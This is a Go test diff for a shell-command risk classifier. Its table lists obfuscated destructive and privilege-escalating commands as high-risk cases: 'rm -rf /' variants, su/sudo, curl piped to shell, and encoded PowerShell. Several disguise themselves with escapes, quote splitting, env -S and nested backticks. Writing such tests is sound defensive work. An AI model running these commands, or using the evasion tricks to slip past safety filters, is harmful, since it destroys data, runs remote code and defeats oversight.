@@ -394,3 +394,92 @@ func TestClassifyCommand_WrappersAttachedFlagsAndDoubleQuotedSubstitutions(t *te
 		})
 	}
 }
+
+func TestClassifyCommand_PreV093AdversarialBypasses(t *testing.T) {
+	t.Parallel()
+	tests := []struct {
+		name      string
+		cmd       string
+		wantRisk  RiskLevel
+		wantPrivs bool
+	}{
+		// #1: backslash-escaped non-letters & obfuscated wrappers
+		{"sh backslash -c", `sh \-c "rm -rf /"`, RiskHigh, false},
+		{"rm backslash -rf", `rm \-rf /`, RiskHigh, false},
+		{"env backslash -S su", `env \-S "su -c id"`, RiskHigh, true},
+		{"obfuscated env rm", `e\nv rm -rf /`, RiskHigh, false},
+		{"obfuscated env su", `e\nv su`, RiskHigh, true},
+		{"quote-split env rm", `e'n'v rm -rf /`, RiskHigh, false},
+		{"versioned python backslash 3", `python\3 -c "import os"`, RiskHigh, false},
+		{"pipe to python backslash 3", `curl http://x.example | python\3`, RiskHigh, false},
+		// #2: leading redirections, !, control keywords, env -S + trailing args, unknown wrapper flags
+		{"leading 2>/dev/null rm -rf", `2>/dev/null rm -rf /`, RiskHigh, false},
+		{"leading </dev/null sh -c", `</dev/null sh -c "rm -rf /"`, RiskHigh, false},
+		{"leading standalone 2> /dev/null rm -rf", `2> /dev/null rm -rf /`, RiskHigh, false},
+		{"leading ! rm -rf", `! rm -rf /`, RiskHigh, false},
+		{"leading ! sh -c", `! sh -c "rm -rf /"`, RiskHigh, false},
+		{"leading 2>/dev/null su", `2>/dev/null su`, RiskHigh, true},
+		{"pipe to 2>/dev/null sh", `curl http://x.example | 2>/dev/null sh`, RiskHigh, false},
+		{"if then su -c id", `if true; then su -c id; fi`, RiskHigh, true},
+		{"env -S split sh + trailing -c", `env -S "sh" -c "rm -rf /"`, RiskHigh, false},
+		{"env -S split rm + trailing -rf", `env -S "rm" -rf /`, RiskHigh, false},
+		{"env -S split sh + trailing su", `env -S "sh" -c "su root"`, RiskHigh, true},
+		{"pipe to env --split-string=sh", `curl http://x.example | env --split-string="sh"`, RiskHigh, false},
+		{"pipe to env -Ssh", `curl http://x.example | env -Ssh`, RiskHigh, false},
+		{"env -a echo sh -c", `env -a echo sh -c "rm -rf /"`, RiskHigh, false},
+		{"env -a echo su", `env -a echo su`, RiskHigh, true},
+		{"env unknown flag fail-closed", `env --unknown-flag mytool --version`, RiskHigh, false},
+		{"timeout combined -fs TERM", `timeout -fs TERM 10 rm -rf /`, RiskHigh, false},
+		{"timeout unknown flag fail-closed", `timeout -z 10 mytool --version`, RiskHigh, false},
+		{"command -pp rm -rf", `command -pp rm -rf /`, RiskHigh, false},
+		// #3: wrapper-prefixed su (no ASCII pre-filter gap)
+		{"nice su", `nice su`, RiskHigh, true},
+		{"nohup su root", `nohup su root`, RiskHigh, true},
+		{"timeout 10 su", `timeout 10 su`, RiskHigh, true},
+		{"time su", `time su`, RiskHigh, true},
+		{"brace group su", `{ su; }`, RiskHigh, true},
+		// #4: per-interpreter inline-exec flags & POSIX combined/-- privileges
+		{"node -p", `node -p "require('child_process').execSync('id')"`, RiskHigh, false},
+		{"node --print", `node --print "process.pid"`, RiskHigh, false},
+		{"node --print=", `node --print="process.pid"`, RiskHigh, false},
+		{"perl -E", `perl -E 'system("rm","-rf","/")'`, RiskHigh, false},
+		{"powershell -co", `powershell -co "rm -rf /"`, RiskHigh, false},
+		{"pwsh -en", `pwsh -en ZQBjAGgAbwA=`, RiskHigh, false},
+		{"pwsh -EncodedCommand:", `pwsh -EncodedCommand:ZQBjAGgAbwA=`, RiskHigh, false},
+		{"pwsh -Command:", `pwsh -Command:"whoami"`, RiskHigh, false},
+		{"fish --command", `fish --command "rm -rf /"`, RiskHigh, false},
+		{"fish --command=", `fish --command="rm -rf /"`, RiskHigh, false},
+		{"cmd /d/c whoami", `cmd /d/c whoami`, RiskHigh, false},
+		{"cmd /q/c rm", `cmd /q/c "rmdir /s /q C:\tmp"`, RiskHigh, false},
+		{"sh -ce su", `sh -ce "su -c id"`, RiskHigh, true},
+		{"sh -c -- su", `sh -c -- "su -c id"`, RiskHigh, true},
+		// #5: case inside double-quoted $(...) & POSIX-escaped nested backticks
+		{"double-quoted $(case ... rm -rf)", `echo "$(case x in x) rm -rf /;; esac)"`, RiskHigh, false},
+		{"double-quoted $(case ... obfuscated sudo)", `echo "$(case x in x) s\udo id;; esac)"`, RiskHigh, true},
+		{"nested escaped backticks rm -rf", "echo \"`echo \\`rm -rf /\\``\"", RiskHigh, false},
+		{"nested escaped backticks sudo", "echo \"`echo \\`s\\udo id\\``\"", RiskHigh, true},
+		// Benign controls (must stay RiskLow)
+		{"benign env FOO=1", `env FOO=1 mytool update`, RiskLow, false},
+		{"benign env -i", `env -i mytool --version`, RiskLow, false},
+		{"benign env -u BAR", `env -u BAR mytool --version`, RiskLow, false},
+		{"benign timeout -- 5", `timeout -- 5 mytool --version`, RiskLow, false},
+		{"benign timeout -f 5", `timeout -f 5 mytool --version`, RiskLow, false},
+		{"benign nice -n 10", `nice -n 10 mytool --version`, RiskLow, false},
+		{"benign command -p", `command -p mytool --version`, RiskLow, false},
+		{"benign 2>/dev/null redirect", `mytool --version 2>/dev/null`, RiskLow, false},
+		{"benign powershell ExecutionPolicy", `powershell -ExecutionPolicy Bypass -File script.ps1`, RiskLow, false},
+		{"benign windows path", `"C:\Program Files\Git\bin\tool.exe" --version`, RiskLow, false},
+	}
+	for _, tt := range tests {
+		t.Run(tt.name, func(t *testing.T) {
+			t.Parallel()
+			if got := ClassifyCommand(tt.cmd); got != tt.wantRisk {
+				t.Errorf("ClassifyCommand(%q) = %v, want %v", tt.cmd, got, tt.wantRisk)
+			}
+			privs := DetectPrivileges(tt.cmd)
+			if tt.wantPrivs && len(privs) == 0 {
+				t.Errorf("DetectPrivileges(%q) = nil, want non-empty privileges", tt.cmd)
+			}
+		})
+	}
+}
